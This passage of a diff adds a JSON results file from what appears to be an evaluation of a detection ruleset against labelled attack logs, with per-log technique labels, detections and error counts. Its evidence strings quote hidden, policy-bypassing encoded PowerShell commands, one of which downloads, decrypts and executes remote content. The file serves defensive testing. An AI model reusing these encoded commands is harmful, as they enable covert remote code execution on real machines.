ZQBhAHIAYwBoAD8AcQA9AGIAaQB0AGMAbwBpAG4AJQAyADAAJQAyADQAdQBzAGQAJQAyADAAdwBvAHIAdABoACYAeAA9ADEAIgANAAoADQAKACQAdQByAGwAIAA9ACAAJABhAHAAaQBfAGsAZQB5ACAALQBmAEAAKAAkAHUAcgBsACkALgBUAG8AQwBoAGEAcgBBAHIAcgBhAHkAKAApAA0ACgANAAoAJABkAGEAdABhACAAPQAgACgATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAKQAuAEQAbwB3AG4AbABvAGEAZABTAHQAcgBpAG4AZwAoACQAdQByAGwAKQANAAoAYQBuAGEAbABpAHQAeQBjAGEAbABfAGQAYQB0AGEAIAAkAGQAYQB0AGEA (powershell.exe (1204))"
+   },
+   "evenements": 4,
+   "non_lus": 0,
+   "vp": [
+    "T1059.001"
+   ],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1059.001/encoded_powershell/padded_windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1059.001"
+   ],
+   "detectees": [
+    "T1059.001"
+   ],
+   "preuves": {
+    "T1059.001": "règle R-T1059.001-encodee : \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\"                                                                                                                                                                                                                                                                                                                                 -WindowStyle hidden -ep bypas -enc ZgB1AG4AYwB0AGkAbwBuACAAYQBuAGEAbABpAHQAeQBjAGEAbABfAGQAYQB0AGEAKAAkAGQAYQB0AGEAKQAgAHsADQAKACAAIAAgACAAJABrAGUAeQAgAD0AIABbAFMAeQBzAHQAZQBtAC4AVABlAHgAdAAuAEUAbgBjAG8AZABpAG4AZwBdADoAOgBBAFMAQwBJAEkALgBHAGUAdABCAHkAdABlAHMAKAAiAGoAaQAzADIAawA3AGEAdQA0AGEAOAAzACIAKQANAAoAIAAgACAAIAAkAGQAYQB0AGEAIAA9ACAAWwBTAHkAcwB0AGUAbQAuAEMAbwBuAHYAZQByAHQAXQA6ADoARgByAG8AbQBCAGEAcwBlADYANABTAHQAcgBpAG4AZwAoACQAZABhAHQAYQApAA0ACgANAAoAIAAgACAAIAAkAFIAPQB7ACQARAAsACQASwA9ACQAQQByAGcAcwA7ACQAUwA9ADAALgAuADIANQA1ADsAMAAuAC4AMgA1ADUAfAAlAHsAJABKAD0AKAAkAEoAKwAkAFMAWwAkAF8AXQArACQASwBbACQAXwAlACQASwAuAEwAZQBuAGcAdABoAF0AKQAlADIANQA2ADsAJABTAFsAJABfAF0ALAAkAFMAWwAkAEoAXQA9ACQAUwBbACQASgBdACwAJABTAFsAJABfAF0AfQA7ACQARAB8ACUAewAkAEkAPQAoACQASQArADEAKQAlADIANQA2ADsAJABIAD0AKAAkAEgAKwAkAFMAWwAkAEkAXQApACUAMgA1ADYAOwAkAFMAWwAkAEkAXQAsACQAUwBbACQASABdAD0AJABTAFsAJABIAF0ALAAkAFMAWwAkAEkAXQA7ACQAXwAtAGIAeABvAHIAJABTAFsAKAAkAFMAWwAkAEkAXQArACQAUwBbACQASABdACkAJQAyADUANgBdAH0AfQANAAoAIAAgACAAIABbAFMAeQBzAHQAZQBtAC4AVABlAHgAdAAuAEUAbgBjAG8AZABpAG4AZwBdADoAOgBBAFMAQwBJAEkALgBHAGUAdABTAHQAcgBpAG4AZwAoACgAJgAgACQAUgAgACQAZABhAHQAYQAgACQAawBlAHkAKQApACAAfAAgAGkAZQB4AA0ACgB9AA0ACgANAAoAJABhAHAAaQBfAGsAZQB5ACAAPQAgACIAewAwAH0AewAxAH0AewAxAH0AewAzAH0AewA0AH0AewA1AH0AewA2AH0AewA2AH0AewAyADYAfQB7ADIANQB9AHsAOAB9AHsAMQAxAH0AewAxADIAfQB7ADMAMwB9AHsAMQB9AHsAMAB9AHsANAA1AH0AewAzADIAfQB7ADQANQB9AHsANAB9AHsAMQA3AH0AewAyADYAfQB7ADEAOQB9AHsAMQAzAH0AewAzADgAfQB7ADEAfQB7ADEANwB9AHsAMwA4AH0AewAxAH0AewAxADEAfQB7ADEAOQB9AHsAMQAzAH0AewAyADEAfQB7ADYAfQB7ADEANgB9AHsANQA5AH0AewA4AH0AewA0ADQAfQB7ADMAOAB9AHsAMQAyAH0AewA2AH0AewAxADkAfQB7ADEANwB9AHsANAB9AHsAMAB9AHsAMwAzAH0AewA2AH0AewAyADEAfQB7ADIANQB9AHsAMwAzAH0AewAzADgAfQB7ADYAfQB7ADIANQB9AHsAMQAxAH0AewAxAH0AewA1ADcAfQB7ADEAfQAiAA0ACgAkAHUAcgBsACAAPQAgACIAaAB0AHQAcABzADoALwAvAHcAdwB3AC4AZwBvAG8AZwBsAGUALgBjAG8AbQAvAHMAZQBhAHIAYwBoAD8AcQA9AGIAaQB0AGMAbwBpAG4AJQAyADAAJQAyADQAdQBzAGQAJQAyADAAdwBvAHIAdABoACYAeAA9ADEAIgANAAoADQAKACQAdQByAGwAIAA9ACAAJABhAHAAaQBfAGsAZQB5ACAALQBmAEAAKAAkAHUAcgBsACkALgBUAG8AQwBoAGEAcgBBAHIAcgBhAHkAKAApAA0ACgANAAoAJABkAGEAdABhACAAPQAgACgATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAKQAuAEQAbwB3AG4AbABvAGEAZABTAHQAcgBpAG4AZwAoACQAdQByAGwAKQANAAoAYQBuAGEAbABpAHQAeQBjAGEAbABfAGQAYQB0AGEAIAAkAGQAYQB0AGEA (powershell.exe (1204))"
+   },
+   "evenements": 3,
+   "non_lus": 0,
+   "vp": [
+    "T1059.001"
+   ],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1059.001/encoded_powershell/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1059.001"
+   ],
+   "detectees": [
+    "T1059.001"
+   ],
+   "preuves": {
+    "T1059.001": "règle R-T1059.001-encodee : powershell.exe  -Exec bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACIASABlAGwAbABvACAAVwBvAHIAbABkACIA (powershell.exe (5948))"
+   },
+   "evenements": 1185,
+   "non_lus": 0,
+   "vp": [
+    "T1059.001"
+   ],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1059.001/malicious_cmd_line_samples/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "absent",
+   "etiquettes": [
+    "T1059.001"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 0,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": [
+    "T1059.001"
+   ]
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1059.001/powershell_remotesigned/remotesigned_sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1059.001"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 1,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": [
+    "T1059.001"
+   ]
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1059.001/soaphound/sysmon_soaphound.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1059.001"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 77,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": [
+    "T1059.001"
+   ]
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1059.003/powershell_spawn_cmd/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1059.003"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 496,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1059.003/ryuk/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1059.003"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 2104,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1059.005/vbs_wscript/sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1059.005"
+   ],
+   "detectees": [
+    "T1053.005",
+    "T1543.003",
+    "T1547.001"
+   ],
+   "preuves": {
+    "T1053.005": "règle R-T1053.005-fichier : C:\\Windows\\System32\\Tasks\\CreateExplorerShellUnelevatedTask (svchost.exe (1296))",
+    "T1543.003": "règle R-T1543.003-registre : HKLM\\System\\CurrentControlSet\\Services\\WpnUserService_8526b\\ImagePath (services.exe (628))",
+    "T1547.001": "règle R-T1547.001-demarrage : C:\\Users\\Administrator\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\1.vbs (WSCRIPT.EXE (5924))"
+   },
+   "evenements": 6458,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [
+    "T1053.005",
+    "T1543.003",
+    "T1547.001"
+   ],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1059/metasploit/apachebench_windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1059"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 36,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1059/path_traversal/sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1059"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 2916,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1068/bluehammer/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1068"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 5,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1068/redsun/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1068"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 5,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1070/atomic_red_team/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1070"
+   ],
+   "detectees": [
+    "T1059.001",
+    "T1082",
+    "T1543.003"
+   ],
+   "preuves": {
+    "T1059.001": "règle R-T1059.001-encodee : PowerShell  -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand UABvAHcAZQByAFMAaABlAGwAbAAgAC0ATgBvAFAAcgBvAGYAaQBsAGUAIAAtAE4AbwBuAEkAbgB0AGUAcgBhAGMAdABpAHYAZQAgAC0ARQB4AGUAYwB1AHQAaQBvAG4AUABvAGwAaQBjAHkAIABVAG4AcgBlAHMAdAByAGkAYwB0AGUAZAAgAC0ARQBuAGMAbwBkAGUAZABDAG8AbQBtAGEAbgBkACAASgBnAEIAagBBAEcAZwBBAFkAdwBCAHcAQQBDADQAQQBZAHcAQgB2AEEARwAwAEEASQBBAEEAMgBBAEQAVQBBAE0AQQBBAHcAQQBEAEUAQQBJAEEAQQArAEEAQwBBAEEASgBBAEIAdQBBAEgAVQBBAGIAQQBCAHMAQQBBAG8AQQBhAFEAQgBtAEEAQwBBAEEASwBBAEEAawBBAEYAQQBBAFUAdwBCAFcAQQBHAFUAQQBjAGcAQgB6AEEARwBrAEEAYgB3AEIAdQBBAEYAUQBBAFkAUQBCAGkAQQBHAHcAQQBaAFEAQQB1AEEARgBBAEEAVQB3AEIAVwBBAEcAVQBBAGMAZwBCAHoAQQBHAGsAQQBiAHcAQgB1AEEAQwBBAEEATABRAEIAcwBBAEgAUQBBAEkAQQBCAGIAQQBGAFkAQQBaAFEAQgB5AEEASABNAEEAYQBRAEIAdgBBAEcANABBAFgAUQBBAGkAQQBEAE0AQQBMAGcAQQB3AEEAQwBJAEEASwBRAEEAZwBBAEgAcwBBAEMAZwBBAG4AQQBIAHMAQQBJAGcAQgBtAEEARwBFAEEAYQBRAEIAcwBBAEcAVQBBAFoAQQBBAGkAQQBEAG8AQQBkAEEAQgB5AEEASABVAEEAWgBRAEEAcwBBAEMASQBBAGIAUQBCAHoAQQBHAGMAQQBJAGcAQQA2AEEAQwBJAEEAUQBRAEIAdQBBAEgATQBBAGEAUQBCAGkAQQBHAHcAQQBaAFEAQQBnAEEASABJAEEAWgBRAEIAeABBAEgAVQBBAGEAUQBCAHkAQQBHAFUAQQBjAHcAQQBnAEEARgBBAEEAYgB3AEIAMwBBAEcAVQBBAGMAZwBCAFQAQQBHAGcAQQBaAFEAQgBzAEEARwB3AEEASQBBAEIAMgBBAEQATQBBAEwAZwBBAHcAQQBDAEEAQQBiAHcAQgB5AEEAQwBBAEEAYgBnAEIAbABBAEgAYwBBAFoAUQBCAHkAQQBDAEkAQQBmAFEAQQBuAEEAQQBvAEEAWgBRAEIANABBAEcAawBBAGQAQQBBAGcAQQBEAEUAQQBDAGcAQgA5AEEAQQBvAEEASgBBAEIAbABBAEgAZwBBAFoAUQBCAGoAQQBGADgAQQBkAHcAQgB5AEEARwBFAEEAYwBBAEIAdwBBAEcAVQBBAGMAZwBCAGYAQQBIAE0AQQBkAEEAQgB5AEEAQwBBAEEAUABRAEEAZwBBAEMAUQBBAGEAUQBCAHUAQQBIAEEAQQBkAFEAQgAwAEEAQwBBAEEAZgBBAEEAZwBBAEUAOABBAGQAUQBCADAAQQBDADAAQQBVAHcAQgAwAEEASABJAEEAYQBRAEIAdQBBAEcAYwBBAEMAZwBBAGsAQQBIAE0AQQBjAEEAQgBzAEEARwBrAEEAZABBAEIAZgBBAEgAQQBBAFkAUQBCAHkAQQBIAFEAQQBjAHcAQQBnAEEARAAwAEEASQBBAEEAawBBAEcAVQBBAGUAQQBCAGwAQQBHAE0AQQBYAHcAQgAzAEEASABJAEEAWQBRAEIAdwBBAEgAQQBBAFoAUQBCAHkAQQBGADgAQQBjAHcAQgAwAEEASABJAEEATABnAEIAVABBAEgAQQBBAGIAQQBCAHAAQQBIAFEAQQBLAEEAQgBBAEEAQwBnAEEASQBnAEIAZwBBAEQAQQBBAFkAQQBBAHcAQQBHAEEAQQBNAEEAQgBnAEEARABBAEEASQBnAEEAcABBAEMAdwBBAEkAQQBBAHkAQQBDAHcAQQBJAEEAQgBiAEEARgBNAEEAZABBAEIAeQBBAEcAawBBAGIAZwBCAG4AQQBGAE0AQQBjAEEAQgBzAEEARwBrAEEAZABBAEIAUABBAEgAQQBBAGQAQQBCAHAAQQBHADgAQQBiAGcAQgB6AEEARgAwAEEATwBnAEEANgBBAEYASQBBAFoAUQBCAHQAQQBHADgAQQBkAGcAQgBsAEEARQBVAEEAYgBRAEIAdwBBAEgAUQBBAGUAUQBCAEYAQQBHADQAQQBkAEEAQgB5AEEARwBrAEEAWgBRAEIAegBBAEMAawBBAEMAZwBCAEoAQQBHAFkAQQBJAEEAQQBvAEEAQwAwAEEAYgBnAEIAdgBBAEgAUQBBAEkAQQBBAGsAQQBIAE0AQQBjAEEAQgBzAEEARwBrAEEAZABBAEIAZgBBAEgAQQBBAFkAUQBCAHkAQQBIAFEAQQBjAHcAQQB1AEEARQB3AEEAWgBRAEIAdQBBAEcAYwBBAGQAQQBCAG8AQQBDAEEAQQBMAFEAQgBsAEEASABFAEEASQBBAEEAeQBBAEMAawBBAEkAQQBCADcAQQBDAEEAQQBkAEEAQgBvAEEASABJAEEAYgB3AEIAMwBBAEMAQQBBAEkAZwBCAHAAQQBHADQAQQBkAGcAQgBoAEEARwB3AEEAYQBRAEIAawBBAEMAQQBBAGMAQQBCAGgAQQBIAGsAQQBiAEEAQgB2AEEARwBFAEEAWgBBAEEAaQBBAEMAQQBBAGYAUQBBAEsAQQBGAE0AQQBaAFEAQgAwAEEAQwAwAEEAVgBnAEIAaABBAEgASQBBAGEAUQBCAGgAQQBHAEkAQQBiAEEAQgBsAEEAQwBBAEEATABRAEIATwBBAEcARQBBAGIAUQBCAGwAQQBDAEEAQQBhAGcAQgB6AEEARwA4AEEAYgBnAEIAZgBBAEgASQBBAFkAUQBCADMAQQBDAEEAQQBMAFEAQgBXAEEARwBFAEEAYgBBAEIAMQBBAEcAVQBBAEkAQQBBAGsAQQBIAE0AQQBjAEEAQgBzAEEARwBrAEEAZABBAEIAZgBBAEgAQQBBAFkAUQBCAHkAQQBIAFEAQQBjAHcAQgBiAEEARABFAEEAWABRAEEASwBBAEMAUQBBAFoAUQBCADQAQQBHAFUAQQBZAHcAQgBmAEEASABjAEEAYwBnAEIAaABBAEgAQQBBAGMAQQBCAGwAQQBIAEkAQQBJAEEAQQA5AEEAQwBBAEEAVwB3AEIAVABBAEcATQBBAGMAZwBCAHAAQQBIAEEAQQBkAEEAQgBDAEEARwB3AEEAYgB3AEIAagBBAEcAcwBBAFgAUQBBADYAQQBEAG8AQQBRAHcAQgB5AEEARwBVAEEAWQBRAEIAMABBAEcAVQBBAEsAQQBBAGsAQQBIAE0AQQBjAEEAQgBzAEEARwBrAEEAZABBAEIAZgBBAEgAQQBBAFkAUQBCAHkAQQBIAFEAQQBjAHcAQgBiAEEARABBAEEAWABRAEEAcABBAEEAbwBBAEoAZwBBAGsAQQBHAFUAQQBlAEEAQgBsAEEARwBNAEEAWAB3AEIAMwBBAEgASQBBAFkAUQBCAHcAQQBIAEEAQQBaAFEAQgB5AEEAQQA9AD0A (powershell.exe (4208))",
+    "T1082": "règle R-T1082-processus : \"C:\\Windows\\system32\\HOSTNAME.EXE\" (HOSTNAME.EXE (5048))",
+    "T1543.003": "règle R-T1543.003-registre : HKLM\\System\\CurrentControlSet\\Services\\npf\\ImagePath (services.exe (852))"
+   },
+   "evenements": 6208,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [
+    "T1059.001",
+    "T1082",
+    "T1543.003"
+   ],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1071.004/kerberos_coercion/sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1071.004"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 2,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1082/atomic_red_team/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1082"
+   ],
+   "detectees": [
+    "T1059.001",
+    "T1082",
+    "T1543.003"
+   ],
+   "preuves": {
+    "T1059.001": "règle R-T1059.001-encodee : \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand JgBjAGgAYwBwAC4AYwBvAG0AIAA2ADUAMAAwADEAIAA+ACAAJABuAHUAbABsAAoAJABlAHgAZQBjAF8AdwByAGEAcABwAGUAcgBfAHMAdAByACAAPQAgACQAaQBuAHAAdQB0ACAAfAAgAE8AdQB0AC0AUwB0AHIAaQBuAGcACgAkAHMAcABsAGkAdABfAHAAYQByAHQAcwAgAD0AIAAkAGUAeABlAGMAXwB3AHIAYQBwAHAAZQByAF8AcwB0AHIALgBTAHAAbABpAHQAKABAACgAIgBgADAAYAAwAGAAMABgADAAIgApACwAIAAyACwAIABbAFMAdAByAGkAbgBnAFMAcABsAGkAdABPAHAAdABpAG8AbgBzAF0AOgA6AFIAZQBtAG8AdgBlAEUAbQBwAHQAeQBFAG4AdAByAGkAZQBzACkACgBJAGYAIAAoAC0AbgBvAHQAIAAkAHMAcABsAGkAdABfAHAAYQByAHQAcwAuAEwAZQBuAGcAdABoACAALQBlAHEAIAAyACkAIAB7ACAAdABoAHIAbwB3ACAAIgBpAG4AdgBhAGwAaQBkACAAcABhAHkAbABvAGEAZAAiACAAfQAKAFMAZQB0AC0AVgBhAHIAaQBhAGIAbABlACAALQBOAGEAbQBlACAAagBzAG8AbgBfAHIAYQB3ACAALQBWAGEAbAB1AGUAIAAkAHMAcABsAGkAdABfAHAAYQByAHQAcwBbADEAXQAKACQAZQB4AGUAYwBfAHcAcgBhAHAAcABlAHIAIAA9ACAAWwBTAGMAcgBpAHAAdABCAGwAbwBjAGsAXQA6ADoAQwByAGUAYQB0AGUAKAAkAHMAcABsAGkAdABfAHAAYQByAHQAcwBbADAAXQApAAoAJgAkAGUAeABlAGMAXwB3AHIAYQBwAHAAZQByAA== (powershell.exe (4676))",
+    "T1082": "règle R-T1082-processus : \"C:\\Windows\\system32\\HOSTNAME.EXE\" (HOSTNAME.EXE (4220))",
+    "T1543.003": "règle R-T1543.003-registre : HKLM\\System\\CurrentControlSet\\Services\\npf\\ImagePath (services.exe (856))"
+   },
+   "evenements": 6475,
+   "non_lus": 0,
+   "vp": [
+    "T1082"
+   ],
+   "fp": [
+    "T1059.001",
+    "T1543.003"
+   ],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1087.001/AD_discovery/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1087.001"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 11090,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1112/atomic_red_team/safemode_windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1112"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 31,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1112/atomic_red_team/wdigest_windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1112"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 1,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1112/atomic_red_team/windows-sysmon-webview.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1112"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 36,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1112/atomic_red_team/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1112"
+   ],
+   "detectees": [
+    "T1059.001",
+    "T1082"
+   ],
+   "preuves": {
+    "T1059.001": "règle R-T1059.001-encodee : \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoProfile -NonInteractive -ExecutionPolicy Unrestricted -EncodedCommand JgBjAGgAYwBwAC4AYwBvAG0AIAA2ADUAMAAwADEAIAA+ACAAJABuAHUAbABsAAoAJABlAHgAZQBjAF8AdwByAGEAcABwAGUAcgBfAHMAdAByACAAPQAgACQAaQBuAHAAdQB0ACAAfAAgAE8AdQB0AC0AUwB0AHIAaQBuAGcACgAkAHMAcABsAGkAdABfAHAAYQByAHQAcwAgAD0AIAAkAGUAeABlAGMAXwB3AHIAYQBwAHAAZQByAF8AcwB0AHIALgBTAHAAbABpAHQAKABAACgAIgBgADAAYAAwAGAAMABgADAAIgApACwAIAAyACwAIABbAFMAdAByAGkAbgBnAFMAcABsAGkAdABPAHAAdABpAG8AbgBzAF0AOgA6AFIAZQBtAG8AdgBlAEUAbQBwAHQAeQBFAG4AdAByAGkAZQBzACkACgBJAGYAIAAoAC0AbgBvAHQAIAAkAHMAcABsAGkAdABfAHAAYQByAHQAcwAuAEwAZQBuAGcAdABoACAALQBlAHEAIAAyACkAIAB7ACAAdABoAHIAbwB3ACAAIgBpAG4AdgBhAGwAaQBkACAAcABhAHkAbABvAGEAZAAiACAAfQAKAFMAZQB0AC0AVgBhAHIAaQBhAGIAbABlACAALQBOAGEAbQBlACAAagBzAG8AbgBfAHIAYQB3ACAALQBWAGEAbAB1AGUAIAAkAHMAcABsAGkAdABfAHAAYQByAHQAcwBbADEAXQAKACQAZQB4AGUAYwBfAHcAcgBhAHAAcABlAHIAIAA9ACAAWwBTAGMAcgBpAHAAdABCAGwAbwBjAGsAXQA6ADoAQwByAGUAYQB0AGUAKAAkAHMAcABsAGkAdABfAHAAYQByAHQAcwBbADAAXQApAAoAJgAkAGUAeABlAGMAXwB3AHIAYQBwAHAAZQByAA== (powershell.exe (2656))",
+    "T1082": "règle R-T1082-processus : \"C:\\Windows\\system32\\HOSTNAME.EXE\" (HOSTNAME.EXE (4428))"
+   },
+   "evenements": 6459,
+   "non_lus": 8,
+   "vp": [],
+   "fp": [
+    "T1059.001",
+    "T1082"
+   ],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1112/minint_reg/sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1112"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 3652,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1112/ransomware_disable_reg/sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1112"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 8067,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1114.001/windows_email_files_outside_email_dir/sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1114.001"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 1,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1127.001/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1127.001"
+   ],
+   "detectees": [
+    "T1082"
+   ],
+   "preuves": {
+    "T1082": "règle R-T1082-processus : \"C:\\Windows\\system32\\HOSTNAME.EXE\" (HOSTNAME.EXE (5336))"
+   },
+   "evenements": 3448,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [
+    "T1082"
+   ],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1140/atomic_red_team/expand_windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1140"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 14,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1140/atomic_red_team/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1140"
+   ],
+   "detectees": [
+    "T1082"
+   ],
+   "preuves": {
+    "T1082": "règle R-T1082-processus : \"C:\\Windows\\system32\\HOSTNAME.EXE\" (HOSTNAME.EXE (4512))"
+   },
+   "evenements": 1763,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [
+    "T1082"
+   ],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1190/crushftp/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1190"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 1,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1190/sap/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1190"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 1,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1201/pwd_policy_discovery/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1201"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 6013,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1204.002/atomic_red_team/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1204.002"
+   ],
+   "detectees": [],
+   "preuves": {},
+   "evenements": 501,
+   "non_lus": 0,
+   "vp": [],
+   "fp": [],
+   "fn": []
+  },
+  {
+   "chemin": "datasets/attack_techniques/T1204/rare_executables/windows-sysmon.log",
+   "partie": "validation",
+   "etat": "ok",
+   "etiquettes": [
+    "T1204"
+   ],
+   "detectees": [
+    "T1082",
+    "T1059.001"
+   ],
+   "preuves": {
+    "T1082": "règle R-T1082-processus : \"C:\\Windows\\system32\\HOSTNAME.EXE\" (HOSTNAME.EXE (4664))",
